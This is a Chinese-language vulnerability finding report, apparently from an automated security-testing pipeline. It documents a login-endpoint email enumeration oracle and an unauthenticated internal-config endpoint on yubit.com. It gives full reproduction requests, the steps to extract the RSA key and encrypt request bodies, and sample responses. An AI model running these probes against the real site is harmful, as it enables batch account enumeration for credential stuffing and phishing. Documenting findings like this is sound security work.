@@ -1,0 +1,88 @@
+# yubit.com：登录第一步泄露邮箱注册状态（用户枚举）+ perfi global/settings 零鉴权读内部运营配置
+
+## 0. 一句话判据
+两个面都是**零凭据**：
+1. `POST /mapi/user/public/v2/password-auth` 在**校验口令之前**先查账号：未注册邮箱稳定返回
+   `code=20000079 "The account has not been registered."` → 批量判定邮箱是否注册；
+2. `GET /mapi/perfi/trade/api/v1/global/settings` 无需 Cookie/Authorization 即返回内部运营配置
+   （`DEFAULT_RETURN_ACCOUNT`、`RISK_REVERSE_RATE` 及其注释、创建/更新时间）；
+而同一 `/mapi/perfi/trade/api/v1/` 前缀下的 `/accounts`、`/positions` 都要求登录（`code=26200007`），
+说明配置路由漏挂鉴权，不是公开设计。
+
+## 1. 前置条件
+- 无账号、无 Cookie、无 token。
+- 请求体必须加密：前端硬编码 **生产 RSA 公钥**，`RSA-OAEP-SHA256`，明文 JSON 包成 `{"data":"<base64>"}`。
+  取公钥：抓首页 `/` 引用的 `_next/static/chunks/main-app-<hash>.js`（及相邻 chunk）里的 `publicKeyPEM-prod`。
+- 请求头：`Content-Type: application/json`、`platform: pcweb`、`Lang: en-US`。
+- 本机代理可能对这个域 TLS EOF，必要时直连。
+
+## 2. 登录面前置（确认入口存活）
+```http
+GET /en-US/login HTTP/2
+Host: www.yubit.com
+```
+→ 200，页面正常加载。
+
+## 3. 邮箱注册状态 oracle（未注册）
+```http
+POST /mapi/user/public/v2/password-auth HTTP/2
+Host: www.yubit.com
+Content-Type: application/json
+platform: pcweb
+Lang: en-US
+
+{"data":"<base64(RSA-OAEP-SHA256(prodPub, '{"type":"email","email":"<probe@example.com>","password":"Abcd1234!"}'))>"}
+```
+```json
+HTTP/2 200
+{"code":20000079,"data":{"next":0,"left_times":0},"message":"The account has not been registered.","time":...}
+```
+- 对 `admin@ / support@ / test@ / info@` 等地址同样返回 20000079（均未注册），说明判定稳定可批量。
+- 已注册邮箱会进入口令校验分支并给出剩余次数（与 20000079 明确二分）。
+- 阴性对照：明文 body 直发 → `{"code":26200023,"message":"data decryption failed"}`，说明服务端确实先解密后做业务校验。
+- 对照面：`POST /mapi/user/public/v2/register` 先校验验证码 → `{"code":20007009,"message":"The verification code is incorrect..."}`；
+  `POST /mapi/user/public/v2/reset-password` 无 reset_token → `20012037 invalid reset token`。即**只有登录第一步**泄露邮箱存在性。
+
+## 4. perfi 内部配置未授权读取
+```http
+GET /mapi/perfi/trade/api/v1/global/settings HTTP/2
+Host: www.yubit.com
+```
+```json
+HTTP/2 200  (content-length: 487)
+{"code":0,"success":true,"message":"ok","data":{"total":2,"list":[
+ {"os_key":"DEFAULT_RETURN_ACCOUNT","os_content":"1","comment":"赎回账号,0-现货,1-资产",
+  "created_at":"2026-01-13T09:01:18Z","updated_at":"2026-01-13T09:01:18Z"},
+ {"os_key":"RISK_REVERSE_RATE","os_content":"15","comment":"比如值为20即抽取20%的利息用于保证金",
+  "created_at":"2026-01-13T09:01:18Z","updated_at":"2026-01-31T02:44:31Z"}]}}
+```
+鉴权对照（同服务前缀）：
+```http
+GET /mapi/perfi/trade/api/v1/accounts
+→ 200 {"code":26200007}
+```
+→ 业务接口有鉴权、该配置路由没有，属漏挂。
+
+## 5. 判据汇总
+| 观测 | 结论 |
+|---|---|
+| 任意未注册邮箱稳定 20000079 | 登录第一步存在注册状态泄露 |
+| 注册/重置接口先校验验证码/token（20007009 / 20012037） | 泄露仅限登录接口，不是设计上的统一提示 |
+| 明文 body → 26200023 | 服务端确实解密后校验，不是网关层伪造 |
+| perfi `/global/settings` 200 返回 os_key/comment | 内部配置未授权暴露 |
+| 同前缀 `/accounts` → 26200007 | 该路由漏挂鉴权，不是公开接口 |
+
+## 6. 失败时的常见原因
+- `26200023 data decryption failed`：body 没加密 / 公钥取错（要 prod 那把）/ padding 不是 OAEP-SHA256。
+- `20000079` 恒返回但你以为账号存在：该邮箱确实没注册（换已注册对照标识做正样本）。
+- 代理报 TLS EOF：本机网络层问题，改直连或换出口，不要据此判定接口不可达。
+- perfi 接口 404：主机/前缀写错（`/mapi/perfi/trade/api/v1/...`），不要用 www 根路径。
+
+## 7. 影响与边界
+- 枚举结果可直接用于凭据复用验证、钓鱼目标筛选；perfi 配置暴露平台风险/资金参数（赎回归属、利息抽成比例），属非预期内部信息。
+- 均为低危信息面，不涉及 PII、资金操作；不要用枚举结果做批量撞库（有账号锁定策略，见同产品 XFF 分桶条目）。
+
+## 8. 溯源
+- task#10 / finding_id=25（verdict=verified，status=confirmed）；其中 perfi settings 部分为同 finding 合并证据（intent #1998，work#3）。
+- 2026-11-18 在 yubit.com 资产上实测：curl / python requests 直连（平台记录代理 127.0.0.1:21109 故障，TLS EOF）；公钥与接口路径来自 `/_next/static/chunks/main-app-f271cf01c34e99b3.js` 与 `4276-2e7cca5baa4f9eee.js`。
+- 原始请求/响应：`/opt/artex/data/tasks/10/i1998/perfi_settings_evidence.txt`、`results.jsonl`、`results_extra.jsonl`、`results_matrix.jsonl`。
